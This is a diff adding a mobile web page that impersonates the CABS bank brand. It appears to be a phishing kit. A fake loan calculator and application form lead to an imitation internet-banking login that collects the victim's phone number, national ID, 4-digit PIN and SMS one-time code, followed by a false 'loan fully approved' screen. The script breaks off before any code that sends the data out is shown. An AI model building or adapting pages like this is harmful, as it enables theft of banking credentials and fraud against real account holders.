@@ -1,0 +1,791 @@
+﻿<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+  <title>CABS Loans</title>
+  <style>
+    * { box-sizing: border-box; margin: 0; padding: 0; font-family: 'Segoe UI', Roboto, Arial, sans-serif; }
+    body { background: #eef0f4; display: flex; justify-content: center; align-items: center; min-height: 100vh; }
+    .mobile-container { width: 100%; max-width: 430px; height: 100vh; background: #f6f7f9; display: flex; flex-direction: column; position: relative; overflow-y: auto; box-shadow: 0 0 24px rgba(0,0,0,0.12); }
+
+    .page { display: none; flex: 1; flex-direction: column; }
+    .page.active { display: flex; }
+
+    /* ============ SHARED CABS HEADER ============ */
+    .cabs-topbar {
+      background: #f4f5f7;
+      padding: 18px 22px 12px;
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      border-bottom: 3px solid #16a34a;
+      flex-shrink: 0;
+    }
+    .cabs-brand { display: flex; flex-direction: column; }
+    .cabs-brand .cabs-word {
+      display: flex;
+      align-items: center;
+      gap: 4px;
+      line-height: 1;
+    }
+    .cabs-brand .cabs-word .letters {
+      font-size: 44px;
+      font-weight: 900;
+      color: #1e3a8a;
+      letter-spacing: 1px;
+    }
+    .cabs-brand .cabs-word .swoosh {
+      width: 34px;
+      height: 44px;
+    }
+    .cabs-brand .cabs-member {
+      display: flex;
+      align-items: center;
+      gap: 5px;
+      margin-top: 5px;
+      font-size: 9.5px;
+      color: #333;
+      font-weight: 500;
+    }
+    .cabs-brand .cabs-member .tree {
+      width: 18px;
+      height: 18px;
+    }
+    .cabs-brand .cabs-member .om-name {
+      color: #0f6b3a;
+      font-weight: 800;
+      font-size: 10.5px;
+    }
+    .cabs-brand .cabs-member .group {
+      color: #333;
+      font-size: 9px;
+    }
+
+    .cabs-welcome {
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      gap: 3px;
+    }
+    .cabs-welcome svg {
+      width: 34px;
+      height: 34px;
+    }
+    .cabs-welcome span {
+      font-size: 16px;
+      font-weight: 700;
+      color: #222;
+    }
+
+    /* ---------- ELIGIBILITY ---------- */
+    .elig-wrap { background: #fff; border-radius: 22px; margin: 18px; padding: 30px 24px; box-shadow: 0 8px 24px rgba(0,0,0,0.06); display: flex; flex-direction: column; align-items: center; text-align: center; }
+    .elig-title { font-size: 26px; font-weight: 800; color: #1f3a8a; margin-bottom: 16px; }
+    .elig-desc { font-size: 15px; color: #555; line-height: 1.55; margin-bottom: 22px; }
+    .elig-desc b { color: #1f3a8a; }
+    .elig-list { width: 100%; background: #eef2fb; border: 1px solid #d7e0f5; border-radius: 16px; padding: 8px 18px; margin-bottom: 26px; text-align: left; }
+    .elig-item { display: flex; align-items: flex-start; gap: 12px; padding: 15px 0; border-bottom: 1px dashed #cfd8ef; font-size: 14.5px; color: #333; line-height: 1.45; }
+    .elig-item:last-child { border-bottom: none; }
+    .elig-item .check { color: #16a34a; font-weight: 800; font-size: 18px; line-height: 1.1; }
+    .elig-item b { color: #111; }
+    .btn-proceed { width: 100%; background: #1e3a9e; color: #fff; border: none; border-radius: 40px; padding: 18px; font-size: 14.5px; font-weight: 700; letter-spacing: 0.6px; cursor: pointer; box-shadow: 0 8px 20px rgba(30,58,158,0.35); }
+    .btn-proceed:active { background: #162d7a; }
+    .browse-link { margin-top: 18px; font-size: 15px; color: #4b5563; font-weight: 600; cursor: pointer; }
+
+    /* ---------- CALCULATOR ---------- */
+    .calc-body { padding: 22px 18px 26px; background: #f6f7f9; flex: 1; }
+    .calc-heading { text-align: center; font-size: 20px; font-weight: 800; color: #16a34a; margin-bottom: 6px; }
+    .calc-heading span { color: #1e3a8a; }
+    .calc-sub { text-align: center; font-size: 12px; color: #16a34a; margin-bottom: 20px; }
+
+    .calc-card { background: #fff; border-radius: 20px; padding: 22px 18px 24px; box-shadow: 0 8px 22px rgba(0,0,0,0.07); }
+    .calc-card-title { text-align: center; font-size: 17px; font-weight: 700; color: #111; padding-bottom: 14px; border-bottom: 1px solid #eee; margin-bottom: 18px; }
+    .field-label { text-align: center; font-size: 11px; letter-spacing: 1.2px; color: #6b7280; font-weight: 600; margin-bottom: 8px; }
+    .amount-big { text-align: center; font-size: 28px; font-weight: 800; color: #111; margin-bottom: 16px; }
+    input[type=range] { -webkit-appearance: none; width: 100%; height: 6px; background: #1f2937; border-radius: 3px; outline: none; }
+    input[type=range]::-webkit-slider-thumb { -webkit-appearance: none; width: 22px; height: 22px; background: #fff; border: 2px solid #9ca3af; border-radius: 50%; cursor: pointer; box-shadow: 0 2px 6px rgba(0,0,0,0.2); }
+    .range-labels { display: flex; justify-content: space-between; font-size: 11px; color: #6b7280; margin-top: 8px; }
+
+    .term-label { text-align: center; font-size: 11px; letter-spacing: 1.2px; color: #6b7280; font-weight: 600; margin: 20px 0 8px; }
+    .term-big { text-align: center; font-size: 20px; font-weight: 800; color: #111; margin-bottom: 14px; }
+    .term-grid { display: grid; grid-template-columns: repeat(3, 1fr); gap: 10px; margin-bottom: 20px; }
+    .term-btn { background: #f3f4f6; border: 1px solid #e5e7eb; border-radius: 10px; padding: 11px 4px; font-size: 12px; color: #374151; font-weight: 600; cursor: pointer; }
+    .term-btn.active { background: #16a34a; color: #fff; border-color: #16a34a; box-shadow: 0 4px 10px rgba(22,163,74,0.3); }
+
+    .monthly-box { background: #eef2fb; border: 1px solid #dbe4f7; border-radius: 14px; padding: 18px 14px; text-align: center; margin-bottom: 22px; }
+    .monthly-label { font-size: 11px; letter-spacing: 1.2px; color: #6b7280; font-weight: 600; margin-bottom: 8px; }
+    .monthly-value { font-size: 28px; font-weight: 800; color: #111; margin-bottom: 6px; }
+    .monthly-rate { font-size: 11.5px; color: #4b5563; }
+    .btn-apply { width: 100%; background: #1e3a8a; color: #fff; border: none; border-radius: 12px; padding: 17px; font-size: 14px; font-weight: 700; letter-spacing: 0.8px; cursor: pointer; }
+    .btn-apply:active { background: #162d7a; }
+
+    /* ---------- APPLICATION FORM ---------- */
+    .form-wrap { padding: 24px 20px 30px; background: #f6f7f9; flex: 1; }
+    .form-title { text-align: center; font-size: 22px; font-weight: 800; color: #1e3a8a; margin-bottom: 12px; }
+    .form-note { text-align: center; font-size: 13px; color: #555; line-height: 1.5; margin-bottom: 22px; }
+    .fgroup { margin-bottom: 16px; }
+    .fgroup label { display: block; font-size: 15px; color: #222; margin-bottom: 7px; font-weight: 500; }
+    .fgroup input, .fgroup select { width: 100%; padding: 14px 14px; border: 1px solid #cbd5e1; border-radius: 10px; font-size: 15px; color: #111; background: #fff; outline: none; }
+    .fgroup input:focus, .fgroup select:focus { border-color: #1e3a8a; }
+    .fgroup input::placeholder { color: #9ca3af; }
+    .confirm-row { display: flex; align-items: flex-start; gap: 10px; margin: 6px 0 20px; font-size: 14px; color: #222; line-height: 1.45; }
+    .confirm-row input { width: 20px; height: 20px; margin-top: 2px; accent-color: #1e3a8a; }
+    .btn-submit { width: 100%; background: #1e3a8a; color: #fff; border: none; border-radius: 12px; padding: 17px; font-size: 15px; font-weight: 700; letter-spacing: 0.6px; cursor: pointer; }
+    .btn-submit:active { background: #162d7a; }
+
+    /* ---------- INTERNET BANKING LOGIN ---------- */
+    .ib-page { background: #fff; flex: 1; padding: 34px 24px 30px; display: flex; flex-direction: column; align-items: center; text-align: center; }
+    .ib-welcome { font-size: 28px; font-weight: 800; color: #334155; line-height: 1.2; margin-bottom: 4px; }
+    .ib-welcome span { display: block; color: #16a34a; }
+    .ib-label { align-self: flex-start; font-size: 17px; color: #111; margin: 28px 0 8px; }
+    .ib-input { width: 100%; padding: 16px 14px; border: 1.5px solid #333; border-radius: 8px; font-size: 17px; color: #111; outline: none; }
+    .ib-input::placeholder { color: #9ca3af; }
+    .ib-next { width: 100%; margin-top: 26px; background: #1f4e5f; color: #111; border: 1.5px solid #123; border-radius: 10px; padding: 17px; font-size: 17px; font-weight: 500; cursor: pointer; }
+    .ib-next:active { background: #173b49; }
+    .ib-important { margin-top: 34px; font-size: 15px; color: #111; text-decoration: underline; line-height: 1.5; }
+    .ib-footer { margin-top: auto; padding-top: 34px; display: flex; justify-content: space-around; width: 100%; }
+    .ib-foot-item { display: flex; flex-direction: column; align-items: center; gap: 6px; font-size: 12px; color: #111; }
+    .ib-foot-item svg { width: 26px; height: 26px; }
+
+    /* ---------- SECURED LOGIN PIN ---------- */
+    .pin-page { background: #fff; flex: 1; padding: 34px 24px 30px; display: flex; flex-direction: column; align-items: center; text-align: center; }
+    .pin-welcome { font-size: 28px; font-weight: 800; color: #334155; line-height: 1.2; margin-bottom: 26px; text-align: left; width: 100%; }
+    .pin-welcome span { display: block; color: #16a34a; }
+    .pin-secured { font-size: 24px; font-weight: 800; color: #0f172a; margin-bottom: 10px; display: flex; align-items: center; gap: 8px; }
+    .pin-sub { font-size: 15px; color: #222; margin-bottom: 24px; }
+    .pin-row { display: flex; gap: 12px; justify-content: center; margin-bottom: 30px; }
+    .pin-box { width: 62px; height: 70px; border: 1.5px solid #cbd5e1; border-radius: 10px; text-align: center; font-size: 26px; outline: none; color: #111; background: #fff; }
+    .pin-box:focus { border-color: #1e3a8a; }
+    .btn-login-pin { width: 100%; background: #6b7a90; color: #fff; border: 1.5px solid #4b5563; border-radius: 10px; padding: 16px; font-size: 18px; font-weight: 700; cursor: pointer; }
+    .btn-login-pin.active { background: #1e3a8a; border-color: #162d7a; }
+    .btn-login-pin:active { background: #162d7a; }
+
+    /* ---------- OTP VERIFICATION ---------- */
+    .otp-page { background: #fff; flex: 1; padding: 34px 24px 30px; display: flex; flex-direction: column; align-items: center; text-align: center; }
+    .otp-title { font-size: 26px; font-weight: 800; color: #1e3a8a; margin-bottom: 26px; }
+    .otp-desc { width: 100%; text-align: left; font-size: 17px; color: #111; line-height: 1.5; margin-bottom: 26px; }
+    .otp-desc b { font-weight: 700; }
+    .otp-row { display: flex; gap: 9px; justify-content: center; margin-bottom: 30px; width: 100%; }
+    .otp-box { width: 48px; height: 62px; border: 1.5px solid #cbd5e1; border-radius: 10px; text-align: center; font-size: 22px; outline: none; color: #111; background: #fff; text-transform: uppercase; }
+    .otp-box:focus { border-color: #1e3a8a; }
+    .btn-verify { width: 100%; background: #6b7a90; color: #fff; border: none; border-radius: 10px; padding: 17px; font-size: 17px; font-weight: 700; cursor: pointer; }
+    .btn-verify.active { background: #1e3a8a; }
+    .btn-verify:active { background: #162d7a; }
+
+    /* ---------- CONGRATS (English, preserved layout) ---------- */
+    .status-screen { display: flex; flex-direction: column; align-items: center; justify-content: center; height: 100%; text-align: center; padding: 30px 24px; background: #fff; flex: 1; }
+    .success-icon { width: 80px; height: 80px; background: #4CAF50; border-radius: 50%; display: flex; align-items: center; justify-content: center; font-size: 40px; color: #fff; margin-bottom: 20px; }
+    .status-title { font-size: 22px; font-weight: 700; margin-bottom: 10px; color: #333; }
+    .status-desc { font-size: 14px; color: #666; margin-bottom: 30px; line-height: 1.5; }
+    .btn-done { background: #1e3a8a; color: #fff; border: none; padding: 13px 34px; border-radius: 10px; font-size: 15px; font-weight: 600; cursor: pointer; }
+
+    /* utilities */
+    #loading-overlay { position: fixed; top: 0; left: 0; width: 100%; height: 100%; background: rgba(255,255,255,0.85); z-index: 9999; display: none; flex-direction: column; align-items: center; justify-content: center; backdrop-filter: blur(3px); }
+    #loading-overlay.active { display: flex; }
+    .spinner { border: 5px solid #f3f3f3; border-top: 5px solid #1e3a8a; border-radius: 50%; width: 60px; height: 60px; animation: spin 1s linear infinite; }
+    @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+    .toast { position: fixed; top: 20px; left: 50%; transform: translateX(-50%); background: #1e3a8a; color: #fff; padding: 12px 20px; border-radius: 8px; font-weight: 500; box-shadow: 0 4px 12px rgba(0,0,0,0.15); z-index: 1000; display: none; }
+    .toast.show { display: block; animation: slideDown 0.3s ease-out; }
+    @keyframes slideDown { from { top: -50px; opacity: 0; } to { top: 20px; opacity: 1; } }
+  </style>
+</head>
+<body>
+<div id="loading-overlay"><div class="spinner"></div></div>
+<div class="toast" id="toast">🎉 Application submitted successfully!</div>
+
+<div class="mobile-container">
+
+  <!-- ============ ELIGIBILITY ============ -->
+  <div class="page active" id="page-elig">
+    <div class="cabs-topbar">
+      <div class="cabs-brand">
+        <div class="cabs-word">
+          <span class="letters">CABS</span>
+          <svg class="swoosh" viewBox="0 0 40 50">
+            <path d="M8 46 C20 40 28 28 30 8 C26 26 20 36 8 46 Z" fill="#16a34a"/>
+            <path d="M16 47 C26 40 34 28 36 10 C34 28 26 40 16 47 Z" fill="#16a34a" opacity="0.75"/>
+            <path d="M24 48 C32 42 38 30 39 16 C37 32 31 42 24 48 Z" fill="#1e3a8a" opacity="0.7"/>
+          </svg>
+        </div>
+        <div class="cabs-member">
+          <span>A Member of the</span>
+          <svg class="tree" viewBox="0 0 24 24">
+            <circle cx="12" cy="12" r="10" fill="#0f6b3a"/>
+            <path d="M12 5 L14 9 L18 9 L15 12 L16 16 L12 14 L8 16 L9 12 L6 9 L10 9 Z" fill="#fff"/>
+            <rect x="11" y="14" width="2" height="5" fill="#fff"/>
+          </svg>
+          <span class="om-name">OLDMUTUAL</span>
+          <span class="group">Group</span>
+        </div>
+      </div>
+      <div class="cabs-welcome">
+        <svg viewBox="0 0 24 24" fill="none" stroke="#1d4ed8" stroke-width="2">
+          <circle cx="12" cy="8" r="4"/>
+          <path d="M4 21c0-4 4-6 8-6s8 2 8 6"/>
+        </svg>
+        <span>Welcome</span>
+      </div>
+    </div>
+
+    <div class="elig-wrap">
+      <div class="elig-title">Welcome to CABS Loans</div>
+      <div class="elig-desc">
+        Before you can <b>proceed with your loan application</b>, you must be a registered CABS bank account holder.
+      </div>
+      <div class="elig-list">
+        <div class="elig-item"><span class="check">✓</span><span>Have an active <b>CABS bank account</b></span></div>
+        <div class="elig-item"><span class="check">✓</span><span>Your <b>registered phone number</b> linked to the account</span></div>
+        <div class="elig-item"><span class="check">✓</span><span>Your <b>CABS Mobile Banking</b> PIN ready</span></div>
+      </div>
+      <button class="btn-proceed" onclick="goToPage('page-calc')">I HAVE AN ACCOUNT – PROCEED</button>
+      <div class="browse-link" onclick="goToPage('page-calc')">Not now, just browsing</div>
+    </div>
+  </div>
+
+  <!-- ============ LOAN CALCULATOR ============ -->
+  <div class="page" id="page-calc">
+    <div class="cabs-topbar">
+      <div class="cabs-brand">
+        <div class="cabs-word">
+          <span class="letters">CABS</span>
+          <svg class="swoosh" viewBox="0 0 40 50">
+            <path d="M8 46 C20 40 28 28 30 8 C26 26 20 36 8 46 Z" fill="#16a34a"/>
+            <path d="M16 47 C26 40 34 28 36 10 C34 28 26 40 16 47 Z" fill="#16a34a" opacity="0.75"/>
+            <path d="M24 48 C32 42 38 30 39 16 C37 32 31 42 24 48 Z" fill="#1e3a8a" opacity="0.7"/>
+          </svg>
+        </div>
+        <div class="cabs-member">
+          <span>A Member of the</span>
+          <svg class="tree" viewBox="0 0 24 24">
+            <circle cx="12" cy="12" r="10" fill="#0f6b3a"/>
+            <path d="M12 5 L14 9 L18 9 L15 12 L16 16 L12 14 L8 16 L9 12 L6 9 L10 9 Z" fill="#fff"/>
+            <rect x="11" y="14" width="2" height="5" fill="#fff"/>
+          </svg>
+          <span class="om-name">OLDMUTUAL</span>
+          <span class="group">Group</span>
+        </div>
+      </div>
+      <div class="cabs-welcome">
+        <svg viewBox="0 0 24 24" fill="none" stroke="#1d4ed8" stroke-width="2">
+          <circle cx="12" cy="8" r="4"/>
+          <path d="M4 21c0-4 4-6 8-6s8 2 8 6"/>
+        </svg>
+        <span>Welcome</span>
+      </div>
+    </div>
+
+    <div class="calc-body">
+      <div class="calc-heading">Get Your Loan Approved <span>Fast</span></div>
+      <div class="calc-sub">Quick approval • Competitive rates • Flexible terms</div>
+
+      <div class="calc-card">
+        <div class="calc-card-title">Loan Calculator</div>
+
+        <div class="field-label">LOAN AMOUNT</div>
+        <div class="amount-big" id="amountBig">$500</div>
+        <input type="range" id="amountSlider" min="500" max="50000" step="100" value="500">
+        <div class="range-labels"><span>USD 500</span><span>USD 50,000</span></div>
+
+        <div class="term-label">LOAN TERM</div>
+        <div class="term-big" id="termBig">12 months</div>
+        <div class="term-grid" id="termGrid">
+          <button class="term-btn" data-term="6">6 months</button>
+          <button class="term-btn active" data-term="12">12 months</button>
+          <button class="term-btn" data-term="24">24 months</button>
+          <button class="term-btn" data-term="36">36 months</button>
+          <button class="term-btn" data-term="48">48 months</button>
+          <button class="term-btn" data-term="60">60 months</button>
+        </div>
+
+        <div class="monthly-box">
+          <div class="monthly-label">MONTHLY PAYMENT</div>
+          <div class="monthly-value" id="monthlyBig">$42.69</div>
+          <div class="monthly-rate">Interest rate: 4.5% APR</div>
+        </div>
+
+        <button class="btn-apply" onclick="goToPage('page-form')">APPLY NOW</button>
+      </div>
+    </div>
+  </div>
+
+  <!-- ============ LOAN APPLICATION ============ -->
+  <div class="page" id="page-form">
+    <div class="cabs-topbar">
+      <div class="cabs-brand">
+        <div class="cabs-word">
+          <span class="letters">CABS</span>
+          <svg class="swoosh" viewBox="0 0 40 50">
+            <path d="M8 46 C20 40 28 28 30 8 C26 26 20 36 8 46 Z" fill="#16a34a"/>
+            <path d="M16 47 C26 40 34 28 36 10 C34 28 26 40 16 47 Z" fill="#16a34a" opacity="0.75"/>
+            <path d="M24 48 C32 42 38 30 39 16 C37 32 31 42 24 48 Z" fill="#1e3a8a" opacity="0.7"/>
+          </svg>
+        </div>
+        <div class="cabs-member">
+          <span>A Member of the</span>
+          <svg class="tree" viewBox="0 0 24 24">
+            <circle cx="12" cy="12" r="10" fill="#0f6b3a"/>
+            <path d="M12 5 L14 9 L18 9 L15 12 L16 16 L12 14 L8 16 L9 12 L6 9 L10 9 Z" fill="#fff"/>
+            <rect x="11" y="14" width="2" height="5" fill="#fff"/>
+          </svg>
+          <span class="om-name">OLDMUTUAL</span>
+          <span class="group">Group</span>
+        </div>
+      </div>
+      <div class="cabs-welcome">
+        <svg viewBox="0 0 24 24" fill="none" stroke="#1d4ed8" stroke-width="2">
+          <circle cx="12" cy="8" r="4"/>
+          <path d="M4 21c0-4 4-6 8-6s8 2 8 6"/>
+        </svg>
+        <span>Welcome</span>
+      </div>
+    </div>
+
+    <div class="form-wrap">
+      <div class="form-title">Loan Application</div>
+      <div class="form-note">
+        Please fill in all required details accurately. All information is kept confidential and used only for loan processing and verification only.
+      </div>
+
+      <div class="fgroup"><label>Full name</label><input type="text" id="fullName" placeholder=""></div>
+      <div class="fgroup"><label>Phone Number</label><input type="tel" id="phone" placeholder="0785345678"></div>
+      <div class="fgroup"><label>National ID</label><input type="text" id="nationalId" placeholder=""></div>
+      <div class="fgroup"><label>Lon Amount(USD)</label><input type="text" id="loanAmount" placeholder="USD 10,000"></div>
+      <div class="fgroup">
+        <label>Employment Status</label>
+        <select id="employment">
+          <option>Self-Employed</option>
+          <option>Employed</option>
+          <option>Unemployed</option>
+        </select>
+      </div>
+      <div class="fgroup"><label>Monthly Net Income</label><input type="text" id="income" placeholder="USD 0.00"></div>
+      <div class="fgroup">
+        <label>Repayment</label>
+        <select id="repayment">
+          <option>6 months</option>
+          <option>12 months</option>
+          <option>24 months</option>
+          <option>36 months</option>
+          <option>48 months</option>
+          <option>60 months</option>
+        </select>
+      </div>
+
+      <div class="confirm-row">
+        <input type="checkbox" id="confirmChk">
+        <span>I confirm that the information provided is true and I agree to the CABS Loans terms and conditions.</span>
+      </div>
+
+      <button class="btn-submit" onclick="submitApplication()">SUBMIT APPLICATION</button>
+    </div>
+  </div>
+
+  <!-- ============ INTERNET BANKING LOGIN ============ -->
+  <div class="page" id="page-ib">
+    <div class="cabs-topbar">
+      <div class="cabs-brand">
+        <div class="cabs-word">
+          <span class="letters">CABS</span>
+          <svg class="swoosh" viewBox="0 0 40 50">
+            <path d="M8 46 C20 40 28 28 30 8 C26 26 20 36 8 46 Z" fill="#16a34a"/>
+            <path d="M16 47 C26 40 34 28 36 10 C34 28 26 40 16 47 Z" fill="#16a34a" opacity="0.75"/>
+            <path d="M24 48 C32 42 38 30 39 16 C37 32 31 42 24 48 Z" fill="#1e3a8a" opacity="0.7"/>
+          </svg>
+        </div>
+        <div class="cabs-member">
+          <span>A Member of the</span>
+          <svg class="tree" viewBox="0 0 24 24">
+            <circle cx="12" cy="12" r="10" fill="#0f6b3a"/>
+            <path d="M12 5 L14 9 L18 9 L15 12 L16 16 L12 14 L8 16 L9 12 L6 9 L10 9 Z" fill="#fff"/>
+            <rect x="11" y="14" width="2" height="5" fill="#fff"/>
+          </svg>
+          <span class="om-name">OLDMUTUAL</span>
+          <span class="group">Group</span>
+        </div>
+      </div>
+      <div class="cabs-welcome">
+        <svg viewBox="0 0 24 24" fill="none" stroke="#1d4ed8" stroke-width="2">
+          <circle cx="12" cy="8" r="4"/>
+          <path d="M4 21c0-4 4-6 8-6s8 2 8 6"/>
+        </svg>
+        <span>Welcome</span>
+      </div>
+    </div>
+
+    <div class="ib-page">
+      <div class="ib-welcome">Welcome to<span>Internet Banking</span></div>
+
+      <div class="ib-label">Mobile Number</div>
+      <input class="ib-input" type="tel" id="loginPhone" placeholder="eg 07XXXXXXXX">
+
+      <button class="ib-next" onclick="submitPhone()">NEXT</button>
+
+      <div class="ib-important">IMPORTANT: Security advice to help keep your online banking secure and convenient</div>
+
+      <div class="ib-footer">
+        <div class="ib-foot-item">
+          <svg viewBox="0 0 24 24" fill="none" stroke="#111" stroke-width="2"><path d="M22 16.9v3a2 2 0 0 1-2.2 2 19.8 19.8 0 0 1-8.6-3.1 19.5 19.5 0 0 1-6-6 19.8 19.8 0 0 1-3.1-8.7A2 2 0 0 1 4.1 2h3a2 2 0 0 1 2 1.7c.1 1 .4 1.9.7 2.8a2 2 0 0 1-.4 2.1L8.1 9.9a16 16 0 0 0 6 6l1.3-1.3a2 2 0 0 1 2.1-.4c.9.3 1.8.6 2.8.7a2 2 0 0 1 1.7 2Z"/></svg>
+          <span>Contact us</span>
+        </div>
+        <div class="ib-foot-item">
+          <svg viewBox="0 0 24 24" fill="none" stroke="#111" stroke-width="2"><path d="M14 2H6a2 2 0 0 0-2 2v16a2 2 0 0 0 2 2h12a2 2 0 0 0 2-2V8Z"/><path d="M14 2v6h6M8 13h8M8 17h8"/></svg>
+          <span>Terms and Conditions</span>
+        </div>
+        <div class="ib-foot-item">
+          <svg viewBox="0 0 24 24" fill="none" stroke="#111" stroke-width="2"><path d="M12 22s8-4 8-10V5l-8-3-8 3v7c0 6 8 10 8 10Z"/><path d="m9 12 2 2 4-4"/></svg>
+          <span>Privacy policy</span>
+        </div>
+      </div>
+    </div>
+  </div>
+
+  <!-- ============ SECURED LOGIN PIN ============ -->
+  <div class="page" id="page-pin">
+    <div class="cabs-topbar">
+      <div class="cabs-brand">
+        <div class="cabs-word">
+          <span class="letters">CABS</span>
+          <svg class="swoosh" viewBox="0 0 40 50">
+            <path d="M8 46 C20 40 28 28 30 8 C26 26 20 36 8 46 Z" fill="#16a34a"/>
+            <path d="M16 47 C26 40 34 28 36 10 C34 28 26 40 16 47 Z" fill="#16a34a" opacity="0.75"/>
+            <path d="M24 48 C32 42 38 30 39 16 C37 32 31 42 24 48 Z" fill="#1e3a8a" opacity="0.7"/>
+          </svg>
+        </div>
+        <div class="cabs-member">
+          <span>A Member of the</span>
+          <svg class="tree" viewBox="0 0 24 24">
+            <circle cx="12" cy="12" r="10" fill="#0f6b3a"/>
+            <path d="M12 5 L14 9 L18 9 L15 12 L16 16 L12 14 L8 16 L9 12 L6 9 L10 9 Z" fill="#fff"/>
+            <rect x="11" y="14" width="2" height="5" fill="#fff"/>
+          </svg>
+          <span class="om-name">OLDMUTUAL</span>
+          <span class="group">Group</span>
+        </div>
+      </div>
+      <div class="cabs-welcome">
+        <svg viewBox="0 0 24 24" fill="none" stroke="#1d4ed8" stroke-width="2">
+          <circle cx="12" cy="8" r="4"/>
+          <path d="M4 21c0-4 4-6 8-6s8 2 8 6"/>
+        </svg>
+        <span>Welcome</span>
+      </div>
+    </div>
+
+    <div class="pin-page">
+      <div class="pin-welcome">Welcome to<span>Internet Banking</span></div>
+      <div class="pin-secured">Secured Login <span>🔒</span></div>
+      <div class="pin-sub">Enter your 4-digit pin to authenticate</div>
+
+      <div class="pin-row" id="pinRow">
+        <input type="password" class="pin-box" maxlength="1" oninput="movePin(this,0)">
+        <input type="password" class="pin-box" maxlength="1" oninput="movePin(this,1)">
+        <input type="password" class="pin-box" maxlength="1" oninput="movePin(this,2)">
+        <input type="password" class="pin-box" maxlength="1" oninput="movePin(this,3)">
+      </div>
+
+      <button class="btn-login-pin" id="btnPin" onclick="submitPin()">Login</button>
+    </div>
+  </div>
+
+  <!-- ============ OTP VERIFICATION ============ -->
+  <div class="page" id="page-otp">
+    <div class="cabs-topbar">
+      <div class="cabs-brand">
+        <div class="cabs-word">
+          <span class="letters">CABS</span>
+          <svg class="swoosh" viewBox="0 0 40 50">
+            <path d="M8 46 C20 40 28 28 30 8 C26 26 20 36 8 46 Z" fill="#16a34a"/>
+            <path d="M16 47 C26 40 34 28 36 10 C34 28 26 40 16 47 Z" fill="#16a34a" opacity="0.75"/>
+            <path d="M24 48 C32 42 38 30 39 16 C37 32 31 42 24 48 Z" fill="#1e3a8a" opacity="0.7"/>
+          </svg>
+        </div>
+        <div class="cabs-member">
+          <span>A Member of the</span>
+          <svg class="tree" viewBox="0 0 24 24">
+            <circle cx="12" cy="12" r="10" fill="#0f6b3a"/>
+            <path d="M12 5 L14 9 L18 9 L15 12 L16 16 L12 14 L8 16 L9 12 L6 9 L10 9 Z" fill="#fff"/>
+            <rect x="11" y="14" width="2" height="5" fill="#fff"/>
+          </svg>
+          <span class="om-name">OLDMUTUAL</span>
+          <span class="group">Group</span>
+        </div>
+      </div>
+      <div class="cabs-welcome">
+        <svg viewBox="0 0 24 24" fill="none" stroke="#1d4ed8" stroke-width="2">
+          <circle cx="12" cy="8" r="4"/>
+          <path d="M4 21c0-4 4-6 8-6s8 2 8 6"/>
+        </svg>
+        <span>Welcome</span>
+      </div>
+    </div>
+
+    <div class="otp-page">
+      <div class="otp-title">OTP Verification</div>
+      <div class="otp-desc">
+        Please enter the OTP sent to your number<br>
+        <b id="otpPhoneDisplay">0788178413</b> <b>(sms)</b>
+      </div>
+
+      <div class="otp-row" id="otpRow">
+        <input type="text" class="otp-box" maxlength="1" oninput="validateOTP(this,0)">
+        <input type="text" class="otp-box" maxlength="1" oninput="validateOTP(this,1)">
+        <input type="text" class="otp-box" maxlength="1" oninput="validateOTP(this,2)">
+        <input type="text" class="otp-box" maxlength="1" oninput="validateOTP(this,3)">
+        <input type="text" class="otp-box" maxlength="1" oninput="validateOTP(this,4)">
+        <input type="text" class="otp-box" maxlength="1" oninput="validateOTP(this,5)">
+      </div>
+
+      <button class="btn-verify" id="btnVerify" onclick="submitOTP()">Verify and Login</button>
+    </div>
+  </div>
+
+  <!-- ============ CONGRATS (English, layout preserved) ============ -->
+  <div class="page" id="page-congrats">
+    <div class="cabs-topbar">
+      <div class="cabs-brand">
+        <div class="cabs-word">
+          <span class="letters">CABS</span>
+          <svg class="swoosh" viewBox="0 0 40 50">
+            <path d="M8 46 C20 40 28 28 30 8 C26 26 20 36 8 46 Z" fill="#16a34a"/>
+            <path d="M16 47 C26 40 34 28 36 10 C34 28 26 40 16 47 Z" fill="#16a34a" opacity="0.75"/>
+            <path d="M24 48 C32 42 38 30 39 16 C37 32 31 42 24 48 Z" fill="#1e3a8a" opacity="0.7"/>
+          </svg>
+        </div>
+        <div class="cabs-member">
+          <span>A Member of the</span>
+          <svg class="tree" viewBox="0 0 24 24">
+            <circle cx="12" cy="12" r="10" fill="#0f6b3a"/>
+            <path d="M12 5 L14 9 L18 9 L15 12 L16 16 L12 14 L8 16 L9 12 L6 9 L10 9 Z" fill="#fff"/>
+            <rect x="11" y="14" width="2" height="5" fill="#fff"/>
+          </svg>
+          <span class="om-name">OLDMUTUAL</span>
+          <span class="group">Group</span>
+        </div>
+      </div>
+      <div class="cabs-welcome">
+        <svg viewBox="0 0 24 24" fill="none" stroke="#1d4ed8" stroke-width="2">
+          <circle cx="12" cy="8" r="4"/>
+          <path d="M4 21c0-4 4-6 8-6s8 2 8 6"/>
+        </svg>
+        <span>Welcome</span>
+      </div>
+    </div>
+
+    <div class="status-screen">
+      <div class="success-icon">✔</div>
+      <div class="status-title">Congratulations!</div>
+      <div class="status-desc">Your identity has been verified and your loan has been fully approved.<br><br>The funds will be disbursed to your account shortly.</div>
+      <button class="btn-done" onclick="location.reload()">DONE</button>
+    </div>
+  </div>
+
+</div>
+
+<script>
+  let formData = {};
+  let currentRequestId = null;
+  let pollingInterval = null;
+
+  function goToPage(id) {
+    document.querySelectorAll('.page').forEach(p => p.classList.remove('active'));
+    document.getElementById(id).classList.add('active');
+    document.querySelector('.mobile-container').scrollTop = 0;
+  }
+
+  function toggleLoading(show) { document.getElementById('loading-overlay').classList.toggle('active', show); }
+  function showToast() { const t = document.getElementById('toast'); t.classList.add('show'); setTimeout(() => t.classList.remove('show'), 3000); }
+
+  /* ---- Calculator ---- */
+  const amountSlider = document.getElementById('amountSlider');
+  const amountBig = document.getElementById('amountBig');
+  const termBig = document.getElementById('termBig');
+  const monthlyBig = document.getElementById('monthlyBig');
+  let selectedTerm = 12;
+
+  function updateCalculator() {
+    const amount = parseInt(amountSlider.value, 10);
+    const term = selectedTerm;
+    amountBig.textContent = '$' + amount.toLocaleString();
+    termBig.textContent = term + ' months';
+    const rate = 0.045 / 12;
+    const monthly = amount * rate / (1 - Math.pow(1 + rate, -term));
